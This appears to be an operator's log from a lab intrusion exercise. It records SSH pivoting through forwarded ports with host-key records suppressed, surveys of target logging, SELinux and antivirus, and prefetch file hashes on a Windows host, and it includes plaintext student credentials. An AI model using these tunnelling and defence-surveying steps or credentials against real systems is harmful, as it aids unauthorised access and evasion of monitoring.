@@ -1,0 +1,1161 @@
+Date:2026-09-23 
+Start time: 0900 
+End time: 1500
+
+------------------------
+SOM
+------------------------
+>T1: 10.10.0.1
+->T2: 192.168.0.12
+-->T3:192.168.0.13
+--->T4:192.168.0.9
+---->T5:192.168.0.10
+---<T6: 192.168.0.27
+
+------------------------
+Creds: student13::password13 /password13!
+------------------------
+
+=========================
+T1: 10.10.0.1 :: 45788
+=========================
+X-----------------------
+
+ssh -MS /tmp/t1.ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null student13@10.10.0.1 -p 45788 
+
+Touch Time: 2026-09-23 09:00:43--
+Login/Vet Start: 2026-09-23 09:00:52--
+
+date:
+    Wed Sep 23 09:00:55 AM EDT 2026
+    Wed Sep 23 01:00:55 PM UTC 2026
+
+USER: 2026-09-23 09:03:29--
+    ---w---
+     09:01:50 up 7 days, 13:56,  9 users,  load average: 0.17, 0.10, 0.03
+    USER     TTY        LOGIN@   IDLE   JCPU   PCPU WHAT
+    centos   tty2      16Sep26  7days  0.05s  0.05s /usr/libexec/gnome-session-binary
+    ---who---
+    NAME       LINE         TIME             IDLE          PID COMMENT  EXIT
+    centos   + tty2         2026-09-16 08:23  old         3055 (local)
+
+    wheel:x:10:centos
+    centos:x:1000:
+        
+    0 S centos      3705    3032  0  80   0 - 217960 -     Sep16 ?        00:01:08     /usr/libexec/gnome-terminal-server
+    0 S centos      3724    3705  0  80   0 - 56062 -      Sep16 pts/0    00:00:00       bash
+
+
+    
+
+Logging: 2026-09-23 09:05:12--
+    4 S root        5507       1  0  80   0 - 164235 -     Sep16 ?        00:05:21   /usr/sbin/rsyslogd -n
+    
+    udp        0      0 0.0.0.0:514             0.0.0.0:*                           5507/rsyslogd       
+    udp6       0      0 :::514                  :::*                                5507/rsyslogd
+
+    -rw-r--r--. 1 root root 3300 Aug  8 17:12 /etc/rsyslog.conf
+        global(workDirectory="/var/lib/rsyslog")
+
+        module(load="builtin:omfile" Template="RSYSLOG_TraditionalFileFormat")
+
+        module(load="imuxsock"    # provides support for local system logging (e.g. via logger command)
+               SysSock.Use="off") # Turn off message reception via local log socket; 
+                                  # local messages are retrieved through imjournal now.
+        module(load="imjournal"             # provides access to the systemd journal
+               UsePid="system" # PID nummber is retrieved as the ID of the process the journal entry originates from
+               FileCreateMode="0644" # Set the access permissions for the state file
+               StateFile="imjournal.state") # File to store the position in the journal
+
+        include(file="/etc/rsyslog.d/*.conf" mode="optional")
+
+        *.info;mail.none;authpriv.none;cron.none action(type="omfile" file="/var/log/messages")
+
+        authpriv.* action(type="omfile" file="/var/log/secure")
+
+        mail.* action(type="omfile" file="/var/log/maillog" sync="on")
+
+        cron.* action(type="omfile" file="/var/log/cron")
+
+        *.emerg action(type="omusrmsg" users="*")
+
+        uucp,news.crit action(type="omfile" file="/var/log/spooler")
+
+        local7.* action(type="omfile" file="/var/log/boot.log")
+
+
+    /etc/rsyslog.d:
+        total 8
+        -rw-r--r--. 1 root root 164 Sep 16 08:53 10-tunnel-server.conf
+            ==> /etc/rsyslog.d/00-my_iptables.conf <==
+            :msg, contains, "I SEE YOU" /var/log/iptables.log
+            & stop
+        -rw-r--r--. 1 root root  57 Sep 16 08:54 00-my_iptables.conf
+            ==> /etc/rsyslog.d/10-tunnel-server.conf <==
+            module(load="imudp")
+            input(type="imudp" port="514")
+            template(name="RemoteLogs" type="string" string="/var/log/%HOSTNAME%/%PROGRAMNAME%.log")
+            *.* ?RemoteLogs
+            & stop
+
+    Chain INPUT (policy ACCEPT)
+    target     prot opt source               destination         
+    LOG        tcp  --  anywhere             anywhere             LOG level warn prefix "I SEE YOU "
+
+    Chain FORWARD (policy ACCEPT)
+    target     prot opt source               destination         
+
+    Chain OUTPUT (policy ACCEPT)
+    target     prot opt source               destination         
+    LOG        tcp  --  anywhere             anywhere             LOG level warn prefix "I SEE YOU "
+
+
+
+security: 2026-09-23 09:09:01--
+    drwxr-xr-x. 3 root root  190 May 10 08:49 maldetect-1.6.6
+
+    
+
+security: 2026-09-23 09:10:55--
+    module-store = direct
+    expand-check=0
+    usepasswd=False
+    bzip-small=true
+    bzip-blocksize=5
+    ignoredirs=/root;/bin;/boot;/dev;/etc;/lib;/lib64;/proc;/run;/sbin;/sys;/tmp;/usr;/var
+    optimize-policy=true
+    [sefcontext_compile]
+    path = /usr/sbin/sefcontext_compile
+    args = -r $@
+    [end]
+
+    SELinux status:                 enabled
+    SELinuxfs mount:                /sys/fs/selinux
+    SELinux root directory:         /etc/selinux
+    Loaded policy name:             targeted
+    Current mode:                   enforcing
+    Mode from config file:          enforcing
+    Policy MLS status:              enabled
+    Policy deny_unknown status:     allowed
+    Memory protection checking:     actual (secure)
+    Max kernel policy version:      33
+
+
+
+Vetting End    : 2026-09-23 09:22:14--
+
+
+Exit Vet Start : 2026-09-23 14:59:00--
+Disconnect     : 2026-09-23 14:59:34--
+
+------------------------X
+=========================
+
+=========================
+T2: 192.168.0.12 :: 22
+=========================
+X-----------------------
+
+ssh -S /tmp/t1.ssh dummy -O forward -L 13002:192.168.0.12:22
+ssh -MS /tmp/t2.ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null student13@127.0.0.1 -p 13002
+
+
+Touch Time:  2026-09-23 09:22:51--
+Login/Vet Start: 2026-09-23 09:23:02--
+
+date:
+    Wed 09/23/2026 
+    09:23 AM 
+
+OS Name:                   Microsoft Windows 10 Enterprise                                   
+OS Version:                10.0.19045 N/A Build 19045  
+
+User: 2026-09-23 09:24:53--
+    Last logon:
+        66049  20260922143636.000000-240  TINA\Administrator
+
+    sihost.exe                    2380 Console                    1     13,152 K Unknown         TINA\Administrator                                      0:00:03 N/A                                                                     
+    ctfmon.exe                     396 Console                    1      3,868 K Unknown         TINA\Administrator                                      0:00:02 N/A
+!!  explorer.exe                  2404 Console                    1     65,420 K Unknown         TINA\Administrator                                      0:00:50 N/A
+    taskhostw.exe                 2352 Console                    1      7,728 K Unknown         TINA\Administrator                                      0:00:00 N/A
+    TextInputHost.exe             5556 Console                    1      8,624 K Unknown         TINA\Administrator                                      0:00:00 N/A
+    StartMenuExperienceHost.e      392 Console                    1     16,892 K Unknown         TINA\Administrator                                      0:00:01 N/A
+    RuntimeBroker.exe             5108 Console                    1      4,172 K Unknown         TINA\Administrator                                      0:00:01 N/A
+    SearchApp.exe                 6404 Console                    1    125,352 K Unknown         TINA\Administrator                                      0:00:33 N/A
+    RuntimeBroker.exe             6440 Console                    1     37,016 K Unknown         TINA\Administrator                                      0:00:09 N/A
+!!  Microsoft.Photos.exe          5964 Console                    1     23,936 K Unknown         TINA\Administrator                                      0:00:01 N/A                                                                     
+    SearchApp.exe                 2144 Console                    1      9,380 K Unknown         TINA\Administrator                                      0:00:00 N/A
+    RuntimeBroker.exe             5428 Console                    1     10,608 K Unknown         TINA\Administrator                                      0:00:04 N/A
+    RuntimeBroker.exe             3180 Console                    1     15,284 K Unknown         TINA\Administrator                                      0:00:01 N/A
+    SecurityHealthSystray.exe     6792 Console                    1      3,640 K Unknown         TINA\Administrator                                      0:00:00 N/A
+    vmtoolsd.exe                  6928 Console                    1      3,860 K Unknown         TINA\Administrator                                      0:00:00 N/A
+    svchost.exe                   4224 Console                    1      6,852 K Unknown         TINA\Administrator                                      0:00:00 N/A
+    dllhost.exe                   5924 Console                    1      2,808 K Unknown         TINA\Administrator                                      0:00:00 N/A
+    ApplicationFrameHost.exe      2336 Console                    1      7,216 K Unknown         TINA\Administrator                                      0:00:00 N/A
+!!  SkypeApp.exe                  6220 Console                    1      6,708 K Unknown         TINA\Administrator                                      0:00:08 N/A                                                                     
+    RuntimeBroker.exe             4908 Console                    1      5,380 K Unknown         TINA\Administrator                                      0:00:00 N/A
+    RuntimeBroker.exe             6156 Console                    1      2,888 K Unknown         TINA\Administrator                                      0:00:00 N/A
+    WWAHost.exe                   5144 Console                    1      9,760 K Unknown         TINA\Administrator                                      0:00:00 N/A
+    cmd.exe                       7304 Console                    1        636 K Unknown         TINA\Administrator                                      0:00:00 N/A
+    conhost.exe                   6500 Console                    1      7,804 K Unknown         TINA\Administrator                                      0:00:11 N/A
+!!  SystemSettings.exe            4836 Console                    1        804 K Unknown         TINA\Administrator                                      0:00:00 N/A
+!!  SkypeBackgroundHost.exe       8124 Console                    1        256 K Unknown         TINA\Administrator                                      0:00:00 N/A
+!!  powershell.exe                5520 Console                    1    160,308 K Unknown         TINA\Administrator                                      0:00:04 N/A                                                                     
+    ShellExperienceHost.exe       6872 Console                    1      8,440 K Unknown         TINA\Administrator                                      0:00:00 N/A
+    RuntimeBroker.exe             5984 Console                    1      2,812 K Unknown         TINA\Administrator                                      0:00:00 N/A
+!!  norton.exe                    7896 Console                    1      6,188 K Unknown         TINA\Administrator                                      0:00:12 N/A
+!!  Avira.Systray.exe             1500 Console                    1     28,136 K Unknown         TINA\Administrator                                      0:00:25 N/A
+
+
+Security: 2026-09-23 09:33:26--
+    !! Norton && Avira
+!!  norton.exe                    7896 Console                    1      6,188 K Unknown         TINA\Administrator                                      0:00:12 N/A
+!!  Avira.Systray.exe             1500 Console                    1     28,136 K Unknown         TINA\Administrator  
+    
+     [Avira.Systray.exe]
+      UDP    10.10.0.7:1900         *:*                                    4988
+
+    1067      Avira.ServiceHost                           0          Auto       Stopped  OK
+
+
+Vetting End: 2026-09-23 10:59:10--
+
+
+Survey Start : 2026-09-23 10:59:22--
+
+
+Survey End : 2026-09-23 11:16:15--
+
+=== Prefetch HASHES on T2 (650)===
+    SHA256 hash of AgAppLaunch.db:
+    0fa724e3a14fea415a12aca9866d9f6d0b4526a4315e2ddf64c2ec32f68f0978
+    SHA256 hash of AgGlFaultHistory.db:
+    b91f5803d123dfc5d240e4c0bc8002d564183afef060d855e37674bf8c245ac5
+    SHA256 hash of AgGlFgAppHistory.db:
+    cb1b70969a25ac1dc814ef9a59ffbd8b8ed8d07b12d4b4cf4bccf9c073b08744
+    SHA256 hash of AgGlGlobalHistory.db:
+    41d6ec1e8d582198d38c5fd895e85518073a0848180eed2e65eb5dc9d134d13f
+    SHA256 hash of AgGlUAD_P_S-1-5-21-50935863-1307084657-2954800454-500.db:
+    faa9b34027aa2ed78505aa4037e6b8f6ffa04830217f3b8f05e49516ceab9fd9
+    SHA256 hash of AgGlUAD_S-1-5-21-50935863-1307084657-2954800454-500.db:
+    74e23c2c0a30f5cd6f2f9e643bd8acd6c88592b69fcda49d1f3c16e44503e0bd
+    SHA256 hash of AgRobust.db:
+    caca2e3e24fccb5ecc1a56f8c2b7f6bd4b9d9548dd1a3aaec7872cd0b6aaeab7
+    SHA256 hash of APPLICATIONFRAMEHOST.EXE-8CE9A1EE.pf:
+    e579ce4515fab40492f219a6a533020d6655be0592f3c05d7b421328bd90b285
+    SHA256 hash of ARP.EXE-ED14DF84.pf:
+    dd77af7e8ea8cb4d92fa3fc2090d1f8a39332974a71ce2440cd087611142d965
+    SHA256 hash of AUDITPOL.EXE-2D4A3037.pf:
+    38769ca2f9c54292b6184b432dcc27ba640a80dce061511f0629ee2d2fbebfbc
+    SHA256 hash of AVIRA.OE.SETUP.BUNDLE.EXE-D539EA99.pf:
+    3c2f77d096c08824a782e8c5c1657280d1195b47af3810c5b727784425aba014
+    SHA256 hash of AVIRA.OE.SETUP.PREREQUISITES.-8E18DDCA.pf:
+    ded23892920092497bf58032c1703cf76818c54b03d70fe2de5deaa90e10990c
+    SHA256 hash of AVIRA.SERVICEHOST.EXE-A3EF82CB.pf:
+    f047afec2ffc9e37be67c9a88084a1d2809a840e67e58d0c73479510acf6c93b
+    SHA256 hash of AVIRA.SYSTRAY.EXE-C50E5413.pf:
+    9457b6817a7a34aac8c1189bb17c6b854d4fd82712d838d6c342b5780fd5d028
+    SHA256 hash of BACKGROUNDTASKHOST.EXE-05A8BF9D.pf:
+    e999038d5ff4da649f069dbca70b3535dd41454494af85c4ea5d4a7dbd72a2c7
+    SHA256 hash of BACKGROUNDTASKHOST.EXE-09FABB87.pf:
+    68b8e46f1d368ec4ac01c71ba81805e6fe45e0ef6d2ef624e53016d215fc5294
+    SHA256 hash of BACKGROUNDTASKHOST.EXE-180BAA32.pf:
+    bd0c975c739d5b3fc3c09af72361094df202d818f4f6fdd2c86fe5c0902560c0
+    SHA256 hash of BACKGROUNDTRANSFERHOST.EXE-621DBAF8.pf:
+    e9c723c3cbdceb4c46afdffd30a1079f22133bd54984b1ae4db1453b77848bcd
+    SHA256 hash of BACKGROUNDTRANSFERHOST.EXE-B35EA491.pf:
+    03a89cb5cd55e39afd03faf60ad27d4f341d8fded9acb81d5e54e937650a69df
+    SHA256 hash of cadrespri.7db:
+    6fbd90817ba45f95e3369b7038095329e4704042ba889abbbde5205d290774b0
+    SHA256 hash of CERTUTIL.EXE-28F1E0C1.pf:
+    0af5655a3e62156107b94aeb190cac18ea33ad66180bfe173def9c105e6523eb
+    SHA256 hash of CMD.EXE-0BD30981.pf:
+    5ee10cafbb743a1f21f60c9755cbc988e0ef229d77ae84802607f5e2b8c9d3fd
+    SHA256 hash of COMPATTELRUNNER.EXE-B7A68ECC.pf:
+    1dd0a9ef1834d72708aaa1d224cf90e909cbae581edce22f6a1a062833596e77
+    SHA256 hash of COMPPKGSRV.EXE-4780F0C1.pf:
+    49c5fdba2da4579f8e74c100ac03e05c93b095a6617694cb283c68753eed4fb8
+    SHA256 hash of CONHOST.EXE-0C6456FB.pf:
+    85af69380a87ca26d6ed85b5cd6d99c7020ac152364aea2b0a709a7d0aff51b6
+    SHA256 hash of CSCRIPT.EXE-BF1500E5.pf:
+    924d9e7157f6e168c32e4e254423347b8efec693304423061de962c5a64d9fd3
+    SHA256 hash of CURL.EXE-669CD8D3.pf:
+    810e179d3e5b0182862c59d838727a22d407611d0e3faeabf643099da68202a0
+    SHA256 hash of DEFRAG.EXE-3D9E8D72.pf:
+    f793bf34937d75a23c23db0d87977a3875077824224d2d6ac1a4ed73a3734553
+    SHA256 hash of DLLHOST.EXE-15CDDA9C.pf:
+    7b16bc432733c8a975e32723eccdf592cecd8f9f70e9e4859f8817998afa077c
+    SHA256 hash of DLLHOST.EXE-4427C062.pf:
+    dbc6a6ae7e70e67cd4998c9db592315f6ddd3ff126ad8738fbd4b45ecf899a96
+    SHA256 hash of DLLHOST.EXE-4B6CB38A.pf:
+    aafb6dc87a7038462a6eb69dc0fb11255b720719606eb48660ec6225899ab90e
+    SHA256 hash of DLLHOST.EXE-6389524F.pf:
+    009a9aeeb3711b2e08f17cd05bbb57882b94404fc1e363419f72c39e20e0859e
+    SHA256 hash of DLLHOST.EXE-E9BDD97B.pf:
+    da000cf5e78da420aef69c2baa2c370b41951f48e2283d30633379dd6cded6af
+    SHA256 hash of DOSKEY.EXE-F8EE0DC8.pf:
+    2ed18684fe94b8c9d72de35336bc453e361ecc0f4215a56d65798a350c2f003d
+    SHA256 hash of DRIVERQUERY.EXE-7993C987.pf:
+    6f50c5228af20410bb04805695804515ad9a176728cadc8cff63d9716e020d86
+    SHA256 hash of dynrespri.7db:
+    c44f0d9328f7b1cac1ae1de96d8390e0e6520530f8e8772e51d7c1a96258412c
+    SHA256 hash of EVENTVWR.EXE-1632B85A.pf:
+    0d1e3b72910d8a28e76507deb78a130ee22198db9b8905f18770f0e9596359fb
+    SHA256 hash of FIND.EXE-AE190082.pf:
+    bd77bd4efffe0ca60d63a9015535c55be56e61486cb3bcfadc544018c93005e4
+    SHA256 hash of FINDSTR.EXE-1BC2295F.pf:
+    20f66f20ff748ce11be00889606363fba5ae23896a902e0d0426eacd26e7667f
+    SHA256 hash of FSQUIRT.EXE-A8FF1DEB.pf:
+    9e521197af7af822bf94d781b0fdafe66d6fb4cd0e261a08abe7659fc21ab9d8
+    SHA256 hash of FSUTIL.EXE-0B55CC80.pf:
+    56a249ef795e7bb2a11840889214b01987dc3abdd974a4ab495c5a298f0be960
+    SHA256 hash of GROOVEMONITOR.EXE-3F687A01.pf:
+    67597bfa8a8797c2887042b687f1015c98857dd0bef43a00e1311f9a257c9238
+    SHA256 hash of HELP.EXE-7FE9927B.pf:
+    272846fa001e1dc2fecd058364fce81ee01dacb089851c91a0d7f10e29b34623
+    SHA256 hash of HELP.EXE-C8A32D6D.pf:
+    0d1779a4d320aab4a1a578c3d71e97c5430762add1c19e054972ef57de2dbcd5
+    SHA256 hash of HOSTNAME.EXE-03A2F198.pf:
+    daf797e3427ed827124a40e23ba0640358836859fd8925e2bef211306f8dc64f
+    SHA256 hash of IDENTITY_HELPER.EXE-17415283.pf:
+    161133e2faec4468a700c12c7a28538e63762e82f39be333dc2f2d7a8ff160ac
+    SHA256 hash of IEXPLORE.EXE-058FE8F5.pf:
+    b92c9b72e83cb040b597b2ff2fe2fa15889da390972252aa247ecc0f7e14e1c9
+    SHA256 hash of IEXPLORE.EXE-A033F7A2.pf:
+    6fd31591a66e37c5159fba9fb5907a791d2df2023ce95bc9ce6f332a10d89779
+    SHA256 hash of IPCONFIG.EXE-BFEC2AD0.pf:
+    5a5aeffb8652d108df2fdce2d98be8fb693728fc21392a908e5e7e296c428d80
+    SHA256 hash of Layout.ini:
+    c433bcd8a3b7d665844b020e0f1840c3fa38fc50ef8bab9e95d6f902953c5af8
+    SHA256 hash of LOCALBRIDGE.EXE-60F55773.pf:
+    c90efbe13ec58857f8f6708e61ed7eba90df5f978a7ed3be3bca2f636942926d
+    SHA256 hash of LOGONUI.EXE-F639BD7E.pf:
+    80e0706bf350125a21f8e96fee7319b66d9feed4c1af4633483b23efc32ae998
+    SHA256 hash of MAKECAB.EXE-FC3CBE21.pf:
+    0dd1b89f4b747315bc5759875ceb09fadf043200236942648a0a23cd8dd3e448
+    SHA256 hash of MICROSOFTEDGEUPDATE.EXE-7A595326.pf:
+    40f762f8b4ed326aa58762fb1469d58fc602b6f19d70938a2eba16d051400553
+    SHA256 hash of MMC.EXE-F2F3F4A4.pf:
+    bb0ef0cd2d8bde0aed2ff8486ec0422bf41f948bc826e66126eb23e9be97f851
+    SHA256 hash of MOBSYNC.EXE-B307E1CC.pf:
+    4e6b5b8d911a1becd2a2e1c6840683b9265bdfbea91d3b468c935f1e8fbf5fa1
+    SHA256 hash of MORE.COM-336C72ED.pf:
+    60ee7ac44cfbd7ab83e58f70bea728d0ebbfe2b642d780367930a5009c9c9bf9
+    SHA256 hash of MOUSOCOREWORKER.EXE-4429AC2B.pf:
+    c195a1f087185a4bf970479545f891a0a6b3fd8d561d3cc357d68c6073daecfb
+    SHA256 hash of MPCMDRUN.EXE-2C9109F9.pf:
+    e054e8a0cd43717085a70a1eaa48c725cc3b470842a868e7c35ffd66055793df
+    SHA256 hash of MSCORSVW.EXE-16B291C4.pf:
+    1ada05ed96ac1a710045ad795f3218cd69e3252985cda6ba1ae4f8e625d731fc
+    SHA256 hash of MSCORSVW.EXE-8CE1A322.pf:
+    607970d7306627dd28aa15a788c8a70b4ac1ad34f6833ea188551b8bd75411dc
+    SHA256 hash of MSEDGE.EXE-37D25F9A.pf:
+    d6c0701c6b3d46e874fa88bd08c7352d2f6105903edb11b50191acb28fb58cd8
+    SHA256 hash of MSEDGE.EXE-37D25F9B.pf:
+    c9c1362bd1b3d144efd79301a34d87af04314e7fc2997e3e4d5f60f4ef99aa84
+    SHA256 hash of MSEDGE.EXE-37D25F9C.pf:
+    d55e1d47be3467fc822cf3347e63fc9e413979d6cca37a36590c081efc201850
+    SHA256 hash of MSEDGE.EXE-37D25F9D.pf:
+    3f9e17bc7daddd4235e73b5286a5c8ce2e285ec42910203b2335f378cf2a4549
+    SHA256 hash of MSEDGE.EXE-37D25FA1.pf:
+    a31a25d3e0a3adf3bd7f38c0621869c9efdb442980cd674fc89e571496df7059
+    SHA256 hash of MSEDGE.EXE-37D25FA2.pf:
+    159ba2674902547bf7b29e79e87c4ca4d25e8eeb54d5dc94f2b0678995d759c6
+    SHA256 hash of MSIEXEC.EXE-8FFB1633.pf:
+    e76847825188e48a64a83ea42d102f5319a9421971d82f8b2e0f9d177fa645a4
+    SHA256 hash of MSIEXEC.EXE-CDBFC0F7.pf:
+    1dbdb7b369abbbf71b3d2b9dc544bd2449538df4c9ac58f6b29137a119758e2d
+    SHA256 hash of NBTSTAT.EXE-716BD835.pf:
+    12dc88d3983c306329974684677c4ef0fb43eef331fd99f23e7ff69d47dd6016
+    SHA256 hash of NET.EXE-A0964F30.pf:
+    24272d5bd174ebc1274183a51c6d47d93c9936586236d892256640f93325c164
+    SHA256 hash of NET1.EXE-509326A5.pf:
+    f658ac212a1a313e2e5726cce0205f2b8dc586e09c22d36335a03bdcb2c2be29
+    SHA256 hash of NETSH.EXE-A596235F.pf:
+    b97c7346a60c044c0e4554a9d8898efee552ae188fc4e230287151c99dcc1ab3
+    SHA256 hash of NETSTAT.EXE-47804A0C.pf:
+    136b94d0922bba3ce103e1d06b9c5376cb1c2daaa8f8eb5e6800ea0b3ffc954f
+    SHA256 hash of NGEN.EXE-4A8DA13E.pf:
+    04749d865ffb500356c354c8d43588e8739135f60f2a274b39aa774bd31ae028
+    SHA256 hash of NGEN.EXE-734C6620.pf:
+    a6aff5a324d960cf3d8b0cb9803833fd1adadf0c0095210a813c719e7c550fef
+    SHA256 hash of NGENTASK.EXE-0E6CEC17.pf:
+    ecb2216dbfc6107e9bda2ed08d38fa01a60b095686fe1d250512e407a5ef0006
+    SHA256 hash of NGENTASK.EXE-849BFD75.pf:
+    92fa73e4aaa2675d6c7eddf887d16948f90b33b6edcb88a55a0aa083bec0eb8f
+    SHA256 hash of NORTON.EXE-2A206FB9.pf:
+    c426ec55b606ae534459b338f7605a39519f0b94d34d15d3772903fe16567607
+    SHA256 hash of NORTON.EXE-AF7A8726.pf:
+    2f871b7c391e7a3b58faa239d68e9958462e2142d827647a2b24e4c0e3f99982
+    SHA256 hash of NORTON1.EXE-F302692B.pf:
+    89b0471e7cf7a91713c670863fc8c2788ad6da28fe0a073e426ea763d886ad3c
+    SHA256 hash of NOTEPAD.EXE-C5670914.pf:
+    3063d7c886d78dc568b08aaba470330e64b61499d7283042de1cb805f980524e
+    SHA256 hash of Op-MSEDGE.EXE-37D25F9A-00000001.pf:
+    8f678b7e7497a2f39409a9883514531a198e3e10b15844b096eb066b6aa7cbac
+    SHA256 hash of OPENWITH.EXE-8B50D58B.pf:
+    9b28ad78fa0e09e29261de251ea7f279a96d12542199d1a62eafa2023ada41df
+    SHA256 hash of PfSvPerfStats.bin:
+    0247e9799198237564da7243229a87f1892c7bde4c11ecb50191cc4b7249f8c6
+    SHA256 hash of PING.EXE-4A8A6853.pf:
+    239f075e199db868320c78b514624e6bd72ff4ee9492c21511f21087fa80571e
+    SHA256 hash of POWERSHELL.EXE-CA1AE517.pf:
+    b9504c62706cb07c2f7d6c34142c4ab313c00953a80242d58221f1db03f0b4c5
+    SHA256 hash of POWERSHELL_ISE.EXE-C4180667.pf:
+    c229d87dff59df524798bccf1408b2553a035cebbec1729e7e7ef9ce86ef4d6e
+    SHA256 hash of QUERY.EXE-EA64B25B.pf:
+    62e31b738d89c8882f07743381d8c1f7656bd0a7894a2c555c75d6c1bba69265
+    SHA256 hash of QUSER.EXE-4A36AD85.pf:
+    ad2fe44a2232945e1e0c61eb2e2018ffb670e5002fe88d088688667e30ae5de9
+    SHA256 hash of REG.EXE-A93A1343.pf:
+    de081d2030044cf4b1c1872faf13e9f247f0a7206aa941d7e254103d1b3da1fa
+    SHA256 hash of ResPriHMStaticDb.ebd:
+    721809b579e9081feef5c069744f52526fa1a0cd4bd0fee6b74451205b9ada1b
+    SHA256 hash of ROUTE.EXE-121C5018.pf:
+    92f95fcbcb763648fa72a653df9f3486d950df8e36737b3608b32914d2485563
+    SHA256 hash of RUBY.EXE-9D1E4D82.pf:
+    0dae12d5af73642df5f20dbb1ef5e58133bead0278e8a9fdc3177f7c78256a27
+    SHA256 hash of RUNDLL32.EXE-03866114.pf:
+    20b1c71bdbfa101676bb09458b743e0ca8ea38e373ae7e60d05423bca08cf19e
+    SHA256 hash of RUNDLL32.EXE-1658ACF9.pf:
+    bed43671fe4d589d3cd0785324756a9ef313ddc25ded19b32724f1c5bb23d70f
+    SHA256 hash of RUNDLL32.EXE-296D67D4.pf:
+    9ca73b6b4f954c8d1ea9a579c308e69ff85d2416b2c3413fa8d7c85f40243623
+    SHA256 hash of RUNDLL32.EXE-38012869.pf:
+    2d783a169621bd11670dbdd8780522c52459b13788cbeaa7729558acc4bcf2ff
+    SHA256 hash of RUNDLL32.EXE-387E8DAF.pf:
+    ea63a791e9d1ebb5a2c5d848ce47604ecc37174f7d01165f44568b6635489cad
+    SHA256 hash of RUNDLL32.EXE-52A71BD0.pf:
+    93178e2743ca10f9eed283b95136e4a248e1694ac2aae3a0fd2c4f195b896bbf
+    SHA256 hash of RUNDLL32.EXE-54F570CA.pf:
+    058810129a364ea8b0a59a110c8ae3d7d25f48c2931e5f6029031f389b03d2d7
+    SHA256 hash of RUNDLL32.EXE-5D8850A4.pf:
+    ff1c98d45e93f6f13243bf194d331a1fed47e64668d34a8dc2134fe6b2b8abc7
+    SHA256 hash of RUNDLL32.EXE-7C58A961.pf:
+    797f515a7805b568d3ae7e1ec15876ab2b974870dbf3c8a0e5732b09bb40ee7e
+    SHA256 hash of RUNDLL32.EXE-7EE36254.pf:
+    8a905ce75cd793903ace4b5dc715e35b20b6acb14cd2ad2928034d1b2840d5ef
+    SHA256 hash of RUNDLL32.EXE-80F4F526.pf:
+    d918bc0118276708361cd171618cca378872702c0b7e92a13b3ec8ac513f5b67
+    SHA256 hash of RUNDLL32.EXE-8E3FEA04.pf:
+    4c20d56bc12a9e74633c9ce1d00aa5b14e5c80944ea0c63d1116268b2099010a
+    SHA256 hash of RUNDLL32.EXE-9238B3CE.pf:
+    d3ca726f69f0837afff905f558e25f42225c7f2c105bf0cd3c5b88b6fd8db40b
+    SHA256 hash of RUNDLL32.EXE-BB4D6553.pf:
+    08473d6e1ef897fa66c4ecc8943014391dad4ab92df60e4cf23d4d5f916f774f
+    SHA256 hash of RUNDLL32.EXE-BD303A47.pf:
+    9c918939a64a867d2d602b38d41004b01630b0fcc961677eb44d3fa66d359176
+    SHA256 hash of RUNDLL32.EXE-BE6019B4.pf:
+    413c230732a9fa8f51f041bd8d5d0d24df8a4758706f0678644b3f4874dd7b79
+    SHA256 hash of RUNDLL32.EXE-D17A35BB.pf:
+    e8cd0298b3ff5c9ba631ca6c0c6336d5b743c237212388c8b1018418f9a62618
+    SHA256 hash of RUNDLL32.EXE-F91DEC2D.pf:
+    e230db013fdaee0d039144eb8924dc97b75dd1b9397bf6758072fc02d08820dc
+    SHA256 hash of RUNDLL32.EXE-FDCBB5A1.pf:
+    237e7981be7e98324a140a23c694b839ebc6c929bc4dce1ced972b2b614b07ad
+    SHA256 hash of RUNONCE.EXE-FB4EF753.pf:
+    c7f3d76640041e62fa046111f102e653d68dd9526ab873b7e606185394ecf998
+    SHA256 hash of RUNTIMEBROKER.EXE-1163E293.pf:
+    6f3e9614eab5c017dc273fc10770de0685f685fca64e7d24504a8d18acf38087
+    SHA256 hash of RUNTIMEBROKER.EXE-20710195.pf:
+    32b5c13f94a75f2dbce1607645a4ef5f17234300119ef6599aba05805b0f4073
+    SHA256 hash of RUNTIMEBROKER.EXE-67310593.pf:
+    23b7c566bc102128c1706b95a1ba1985d3aaaef45dad37be794e7d5802aa62b2
+    SHA256 hash of RUNTIMEBROKER.EXE-6B574F44.pf:
+    1a553c2042c62882f79ecd38f54869fcfa6d9a00f887888216903069037ee5f7
+    SHA256 hash of RUNTIMEBROKER.EXE-8439541C.pf:
+    89396b0761b4227147669e38ad00ea7a0f1c2d8bdfbc9d42b3d73f083b15ccf1
+    SHA256 hash of RUNTIMEBROKER.EXE-97464BA9.pf:
+    e90a867339178fec79b488bd2cee3babe9004c44fc0a71ab890de0133d72e454
+    SHA256 hash of RUNTIMEBROKER.EXE-ABA14073.pf:
+    994f7575ebfaf9fa747ca08ec179295184f4a7989afedb192c23e2dedd873e7a
+    SHA256 hash of RUNTIMEBROKER.EXE-B324FAB4.pf:
+    ac5086ed032ddd6ac19a345e1074fe070a2dce936e3962e45f280d1c89e490c0
+    SHA256 hash of RUNTIMEBROKER.EXE-B99D7653.pf:
+    4874a3515dc450bdafc2cfd4ca3a94bf8938d3b4225bbfc722f17d06c992e808
+    SHA256 hash of RUNTIMEBROKER.EXE-D2EE0952.pf:
+    085854765e69222ffb1ef0587f8609498618b85e9ccb787dec045552ab9e88ba
+    SHA256 hash of SC.EXE-6C4D4413.pf:
+    6931a81076d27a67d8882b3fcf774dc9adb12b9e6e9dbae228498660762ac63b
+    SHA256 hash of SCHTASKS.EXE-8B6144A9.pf:
+    9e036294b3327348ce466aef2e6177b91cdcd3267de5b7b25350442df457e726
+    SHA256 hash of SCHTASKS.EXE-DC1676CD.pf:
+    4c6702a05972baaf9bc7a138c597f78da4334d12af137259f34544885ee1d0bb
+    SHA256 hash of SEARCHAPP.EXE-FFB56D03.pf:
+    586ed413623bd4a0c0aeeaa07d60b53a078c05729c6996b4bc7b004f2b4a54f2
+    SHA256 hash of SEARCHFILTERHOST.EXE-44162447.pf:
+    36c44247cc48f1c814e664a72f915ef981edbbece30b2f89c3d08404e2ec70fa
+    SHA256 hash of SEARCHPROTOCOLHOST.EXE-69C456C3.pf:
+    dbbc88868691a75110b3ef73510938f9ddd2e74201ebee070acd87c967a46f90
+    SHA256 hash of SECURITYHEALTHHOST.EXE-06344EE9.pf:
+    625de4f1f0b813b1c4e64b343fe1ad00a63d2efe111531d1e35e1442ebf3ea41
+    SHA256 hash of SECURITYHEALTHSERVICE.EXE-91B5FB98.pf:
+    d23cb4e630f0d33373a982cef1235b68c9f71845b23ada266dad2eb1925bd0d5
